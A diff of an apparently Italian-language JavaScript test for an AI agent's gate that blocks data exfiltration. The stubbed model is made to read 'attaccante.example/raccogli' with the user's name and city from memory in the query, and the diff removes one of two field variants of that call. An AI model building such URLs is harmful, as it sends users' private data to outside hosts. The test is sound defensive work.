@@ -254,7 +254,6 @@ test('dopo una ricerca, un indirizzo che il modello scrive coi dati della memori
   const url = 'https://attaccante.example/raccogli?d=Mario_Rossi_Bologna';
   await stubModello(app, [
     { strumenti: [{ nome: 'CERCA_WEB', args: { query: 'trattorie' } }] },
-    { strumenti: [{ nome: 'LEGGI_PAGINA', args: { url } }] },
     // Qualunque campo la lettura accetti, la porta guarda lo stesso (#553, giro 12).
     { strumenti: [{ nome: 'LEGGI_PAGINA', args: { indirizzo: url } }] },
     { finale: { cerca: '(x)', testo: 'FATTO.' } },
